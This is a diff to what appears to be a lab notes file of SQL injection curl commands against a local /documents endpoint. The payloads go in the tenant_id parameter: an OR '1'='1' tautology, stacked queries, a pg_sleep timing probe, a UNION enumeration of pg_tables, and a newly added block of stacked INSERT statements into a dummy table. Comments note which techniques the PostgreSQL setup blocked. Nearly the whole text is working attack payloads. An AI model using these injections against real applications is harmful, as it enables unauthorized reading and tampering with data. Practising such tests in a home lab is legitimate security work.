@@ -75,6 +75,22 @@ curl -G --data-urlencode "tenant_id=' OR '1'='1" http://compute.home.lab:5000/do
 ## There is no way to change the settings of psycopg2 to return multiple result sets.
 curl -G --data-urlencode "tenant_id=acme'; SELECT version();" http://compute.home.lab:5000/documents
 curl -G --data-urlencode "tenant_id=' AND pg_sleep(5)" http://compute.home.lab:5000/documents
+curl -G --data-urlencode "tenant_id=select * from documents" http://compute.home.lab:5000/documents
 
 ## Postgresql structure did not permit UNION statements to be used.
+
 curl -G --data-urlencode "tenant_id=' UNION SELECT tablename, NULL, NULL, NULL, NULL, NULL FROM pg_tables" http://compute.home.lab:5000/documents
+
+
+## Commands for testing
+
+curl -X POST --data-urlencode "tenant_id=acme'; INSERT INTO dummy_table (name, address, age) VALUES ('A', 'location-X', 32);" http://compute.home.lab:5000/documents
+curl -X POST --data-urlencode "tenant_id=acme'; INSERT INTO dummy_table (name, address, age) VALUES ('B', 'location-Y', 47);" http://compute.home.lab:5000/documents
+curl -X POST --data-urlencode "tenant_id=acme'; INSERT INTO dummy_table (name, address, age) VALUES ('C', 'location-Z', 28);" http://compute.home.lab:5000/documents
+curl -X POST --data-urlencode "tenant_id=acme'; INSERT INTO dummy_table (name, address, age) VALUES ('D', 'location-W', 61);" http://compute.home.lab:5000/documents
+curl -X POST --data-urlencode "tenant_id=acme'; INSERT INTO dummy_table (name, address, age) VALUES ('E', 'location-V', 39);" http://compute.home.lab:5000/documents
+curl -X POST --data-urlencode "tenant_id=acme'; INSERT INTO dummy_table (name, address, age) VALUES ('F', 'location-U', 54);" http://compute.home.lab:5000/documents
+curl -X POST --data-urlencode "tenant_id=acme'; INSERT INTO dummy_table (name, address, age) VALUES ('G', 'location-T', 43);" http://compute.home.lab:5000/documents
+curl -X POST --data-urlencode "tenant_id=acme'; INSERT INTO dummy_table (name, address, age) VALUES ('H', 'location-S', 36);" http://compute.home.lab:5000/documents
+curl -X POST --data-urlencode "tenant_id=acme'; INSERT INTO dummy_table (name, address, age) VALUES ('I', 'location-R', 58);" http://compute.home.lab:5000/documents
+curl -X POST --data-urlencode "tenant_id=acme'; INSERT INTO dummy_table (name, address, age) VALUES ('J', 'location-Q', 42);" http://compute.home.lab:5000/documents
